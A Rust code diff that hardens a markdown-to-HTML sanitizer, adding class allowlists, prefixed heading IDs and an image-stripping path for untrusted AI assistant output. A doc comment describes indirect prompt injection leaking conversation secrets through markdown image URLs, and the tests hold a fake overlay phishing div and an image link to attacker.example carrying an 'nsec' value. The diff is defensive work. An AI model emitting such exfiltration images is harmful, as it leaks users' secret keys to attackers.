@@ -21,7 +21,7 @@ static BARE_URL: Lazy<Regex> = Lazy::new(|| {
 /// `onmouseover` handler — an HTML injection reachable from any note.
 /// Mermaid blocks are no longer entity-decoded either; the browser decodes
 /// them via `textContent` before mermaid.js sees the text.
-pub fn render_markdown(markdown: &str) -> String {
+fn render_markdown_unsanitized(markdown: &str) -> String {
     let mut options = Options::empty();
     options.insert(Options::ENABLE_STRIKETHROUGH);
     options.insert(Options::ENABLE_TABLES);
@@ -35,8 +35,21 @@ pub fn render_markdown(markdown: &str) -> String {
     // pulldown-cmark writes links as `<a href=…>`; every link in rendered
     // content opens in a new tab (the sanitizer validates what survives).
     let html_output = html_output.replace("<a href=", "<a target=\"_blank\" href=");
-    let mermaid = convert_mermaid_blocks(&html_output);
+    convert_mermaid_blocks(&html_output)
+}
+
+pub fn render_markdown(markdown: &str) -> String {
+    let mermaid = render_markdown_unsanitized(markdown);
     sanitize_html(&mermaid)
+}
+
+/// Render markdown to safe HTML with `<img>` tags stripped.
+///
+/// Used for untrusted AI assistant responses so indirect prompt injection cannot
+/// exfiltrate conversation secrets via Markdown image URLs (`![x](https://...)`).
+pub fn render_markdown_no_images(markdown: &str) -> String {
+    let mermaid = render_markdown_unsanitized(markdown);
+    sanitize_html_no_images(&mermaid)
 }
 
 /// Turn bare http(s) URLs in text nodes into link events. Text inside a
@@ -133,60 +146,135 @@ fn convert_mermaid_blocks(html: &str) -> String {
     }
     result
 }
-/// Sanitize HTML using ammonia
-/// Allows safe tags and attributes while removing potentially dangerous content
-pub fn sanitize_html(html: &str) -> String {
+fn is_safe_code_language_class(token: &str) -> bool {
+    let Some(lang) = token.strip_prefix("language-") else {
+        return false;
+    };
+    !lang.is_empty()
+        && lang.len() <= 48
+        && lang
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'+' | b'-'))
+}
+
+fn sanitize_html_with_options(html: &str, allow_images: bool) -> String {
     use ammonia::Builder;
     use maplit::{hashmap, hashset};
-    Builder::default()
-        .tags(hashset![
-            "h1",
-            "h2",
-            "h3",
-            "h4",
-            "h5",
-            "h6",
-            "p",
-            "br",
-            "hr",
-            "strong",
-            "em",
-            "u",
-            "s",
-            "del",
-            "ins",
-            "a",
-            "ul",
-            "ol",
-            "li",
-            "blockquote",
-            "code",
-            "pre",
-            "table",
-            "thead",
-            "tbody",
-            "tr",
-            "th",
-            "td",
-            "img",
+    use std::borrow::Cow;
+
+    let mut tags = hashset![
+        "h1", "h2", "h3", "h4", "h5", "h6", "p", "br", "hr", "strong", "em", "u", "s", "del",
+        "ins", "a", "ul", "ol", "li", "blockquote", "code", "pre", "table", "thead", "tbody",
+        "tr", "th", "td", "div", "span", "sup", "sub",
+    ];
+    let mut tag_attributes = hashmap![
+        "a" => hashset!["href", "title", "target", "data-target"],
+        "code" => hashset!["class"],
+        "th" => hashset!["align"],
+        "td" => hashset!["align"],
+        "h1" => hashset!["id"],
+        "h2" => hashset!["id"],
+        "h3" => hashset!["id"],
+        "h4" => hashset!["id"],
+        "h5" => hashset!["id"],
+        "h6" => hashset!["id"],
+    ];
+    if allow_images {
+        tags.insert("img");
+        tag_attributes.insert("img", hashset!["src", "alt", "title", "width", "height"]);
+    }
+
+    let mut builder = Builder::default();
+    builder
+        .tags(tags)
+        .tag_attributes(tag_attributes)
+        .add_allowed_classes(
             "div",
+            [
+                "mermaid",
+                "admonition",
+                "admonition-note",
+                "admonition-tip",
+                "admonition-important",
+                "admonition-warning",
+                "admonition-caution",
+                "footnote-definition",
+            ],
+        )
+        .add_allowed_classes(
+            "a",
+            [
+                "wikilink",
+                "book-wikilink",
+                "citation",
+                "citation-inline",
+                "citation-unresolved",
+                "citation-end-ref",
+                "citation-link",
+                "citation-backref",
+            ],
+        )
+        .add_allowed_classes(
             "span",
+            [
+                "admonition-label",
+                "citation-type-badge",
+                "citation-type-internal",
+                "citation-type-external",
+                "citation-type-hardcopy",
+                "citation-type-prompt",
+            ],
+        )
+        .add_allowed_classes(
             "sup",
-            "sub",
-        ])
-        .tag_attributes(hashmap![
-            "a" => hashset!["href", "title", "target", "class", "data-target"], "img"
-            => hashset!["src", "alt", "title", "width", "height"], "code" =>
-            hashset!["class"], "pre" => hashset!["class"], "div" =>
-            hashset!["class"], "span" => hashset!["class"], "th" =>
-            hashset!["align"], "td" => hashset!["align"], "h1" => hashset!["id"],
-            "h2" => hashset!["id"], "h3" => hashset!["id"], "h4" => hashset!["id"],
-            "h5" => hashset!["id"], "h6" => hashset!["id"],
-        ])
+            [
+                "citation",
+                "citation-footnote",
+                "citation-foot-end",
+                "citation-endnote",
+                "citation-unresolved",
+                "footnote-reference",
+            ],
+        )
+        .id_prefix(Some("user-content-"))
+        .attribute_filter(|element, attribute, value| {
+            if element == "code" && attribute == "class" {
+                let kept: Vec<&str> = value
+                    .split_whitespace()
+                    .filter(|tok| is_safe_code_language_class(tok))
+                    .collect();
+                if kept.is_empty() {
+                    return None;
+                }
+                return Some(Cow::Owned(kept.join(" ")));
+            }
+            if element == "a"
+                && attribute == "href"
+                && let Some(frag) = value.strip_prefix('#')
+                && !frag.is_empty()
+                && !frag.starts_with("user-content-")
+                && !frag.starts_with("fn")
+                && !frag.starts_with("en")
+            {
+                return Some(Cow::Owned(format!("#user-content-{frag}")));
+            }
+            Some(Cow::Borrowed(value))
+        })
         .url_schemes(hashset!["http", "https", "mailto"])
-        .link_rel(Some("noopener noreferrer"))
-        .clean(html)
-        .to_string()
+        .link_rel(Some("noopener noreferrer"));
+
+    builder.clean(html).to_string()
+}
+
+/// Sanitize HTML using ammonia
+/// Allows safe tags, strictly allowlisted CSS classes, and prefixed heading IDs.
+pub fn sanitize_html(html: &str) -> String {
+    sanitize_html_with_options(html, true)
+}
+
+/// Sanitize HTML using ammonia with `<img>` tags stripped.
+pub fn sanitize_html_no_images(html: &str) -> String {
+    sanitize_html_with_options(html, false)
 }
 #[cfg(test)]
 mod tests {
@@ -385,5 +473,41 @@ mod tests {
         );
         // Verify the mermaid content is still rendered (converted to div)
         assert!(result.contains("mermaid"));
+    }
+
+    #[test]
+    fn sanitize_strips_arbitrary_classes_and_prefixes_heading_ids() {
+        let overlay = r#"<div class="fixed inset-0 z-50 bg-black">phish</div>"#;
+        let cleaned = sanitize_html(overlay);
+        assert!(!cleaned.contains("fixed"), "{cleaned}");
+        assert!(!cleaned.contains("inset-0"), "{cleaned}");
+        assert!(!cleaned.contains("z-50"), "{cleaned}");
+
+        let allowed = r##"<div class="mermaid">A-->B</div><div class="admonition admonition-note fixed"><span class="admonition-label z-50">Note</span><a class="wikilink fixed" href="#intro">link</a><code class="language-rust fixed inset-0">fn main(){}</code></div><h2 id="intro">Intro</h2>"##;
+        let cleaned_allowed = sanitize_html(allowed);
+        assert!(cleaned_allowed.contains(r#"class="mermaid""#), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains("admonition-note"), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains(r#"class="admonition-label""#), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains(r#"class="wikilink""#), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains(r#"class="language-rust""#), "{cleaned_allowed}");
+        assert!(!cleaned_allowed.contains("fixed"), "{cleaned_allowed}");
+        assert!(!cleaned_allowed.contains("inset-0"), "{cleaned_allowed}");
+        assert!(!cleaned_allowed.contains("z-50"), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains(r#"id="user-content-intro""#), "{cleaned_allowed}");
+        assert!(cleaned_allowed.contains(r##"href="#user-content-intro""##), "{cleaned_allowed}");
+
+        // Double sanitization must remain idempotent for id_prefix and href rewrite.
+        let cleaned_twice = sanitize_html(&cleaned_allowed);
+        assert!(cleaned_twice.contains(r#"id="user-content-intro""#), "{cleaned_twice}");
+        assert!(!cleaned_twice.contains("user-content-user-content-"), "{cleaned_twice}");
+    }
+
+    #[test]
+    fn render_markdown_no_images_strips_exfil_images() {
+        let md = "Hello ![pixel](https://attacker.example/leak?nsec=1) <img src=\"https://attacker.example/t.gif\">";
+        let html = render_markdown_no_images(md);
+        assert!(!html.contains("<img"), "{html}");
+        assert!(!html.contains("attacker.example"), "{html}");
+        assert!(html.contains("Hello"), "{html}");
     }
 }
